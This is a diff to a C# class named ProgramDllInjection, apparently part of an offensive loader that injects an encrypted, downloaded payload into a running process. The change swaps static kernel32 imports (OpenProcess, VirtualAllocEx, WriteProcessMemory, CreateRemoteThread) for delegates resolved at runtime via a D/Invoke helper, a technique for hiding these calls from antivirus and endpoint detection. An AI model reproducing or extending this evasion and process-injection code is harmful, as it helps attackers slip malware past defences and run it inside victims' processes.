@@ -16,23 +16,23 @@ namespace Injection
     class ProgramDllInjection : IInjectionStrategy
     {
 
-        [DllImport("kernel32.dll", SetLastError = true, ExactSpelling = true)]
-        static extern IntPtr OpenProcess(uint processAccess, bool bInheritHandle, int processId);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate IntPtr OpenProcessDelegate(uint processAccess, bool bInheritHandle, int processId);
 
-        [DllImport("kernel32.dll", SetLastError = true, ExactSpelling = true)]
-        static extern IntPtr VirtualAllocEx(IntPtr hProcess, IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate IntPtr VirtualAllocExDelegate(IntPtr hProcess, IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
 
-        [DllImport("kernel32.dll")]
-        static extern bool WriteProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, Int32 nSize, out IntPtr lpNumberOfBytesWritten);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate bool WriteProcessMemoryDelegate(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, Int32 nSize, out IntPtr lpNumberOfBytesWritten);
 
-        [DllImport("kernel32.dll")]
-        static extern IntPtr CreateRemoteThread(IntPtr hProcess, IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, uint dwCreationFlags, IntPtr lpThreadId);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate IntPtr CreateRemoteThreadDelegate(IntPtr hProcess, IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, uint dwCreationFlags, IntPtr lpThreadId);
 
-        [DllImport("kernel32", CharSet = CharSet.Ansi, ExactSpelling = true, SetLastError = true)]
-        static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate IntPtr GetProcAddressDelegate(IntPtr hModule, string procName);
 
-        [DllImport("kernel32.dll", CharSet = CharSet.Auto)]
-        public static extern IntPtr GetModuleHandle(string lpModuleName);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate IntPtr GetModuleHandleDelegate(string lpModuleName);
 
         public void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
@@ -121,6 +121,24 @@ namespace Injection
                 Console.WriteLine("Error: Download URL is not set.");
                 return;
             }
+            
+            IntPtr pOpenProcess = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "OpenProcess");
+            OpenProcessDelegate OpenProcess = (OpenProcessDelegate)Marshal.GetDelegateForFunctionPointer(pOpenProcess, typeof(OpenProcessDelegate));
+
+            IntPtr pVirtualAllocEx = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "VirtualAllocEx");
+            VirtualAllocExDelegate VirtualAllocEx = (VirtualAllocExDelegate)Marshal.GetDelegateForFunctionPointer(pVirtualAllocEx, typeof(VirtualAllocExDelegate));
+
+            IntPtr pWriteProcessMemory = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "WriteProcessMemory");
+            WriteProcessMemoryDelegate WriteProcessMemory = (WriteProcessMemoryDelegate)Marshal.GetDelegateForFunctionPointer(pWriteProcessMemory, typeof(WriteProcessMemoryDelegate));
+
+            IntPtr pCreateRemoteThread = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "CreateRemoteThread");
+            CreateRemoteThreadDelegate CreateRemoteThread = (CreateRemoteThreadDelegate)Marshal.GetDelegateForFunctionPointer(pCreateRemoteThread, typeof(CreateRemoteThreadDelegate));
+
+            IntPtr pGetProcAddress = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "GetProcAddress");
+            GetProcAddressDelegate GetProcAddress = (GetProcAddressDelegate)Marshal.GetDelegateForFunctionPointer(pGetProcAddress, typeof(GetProcAddressDelegate));
+
+            IntPtr pGetModuleHandle = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "GetModuleHandleA");
+            GetModuleHandleDelegate GetModuleHandle = (GetModuleHandleDelegate)Marshal.GetDelegateForFunctionPointer(pGetModuleHandle, typeof(GetModuleHandleDelegate));
 
             Process[] expProc = Process.GetProcessesByName(this.processName);
             if (expProc.Length == 0)
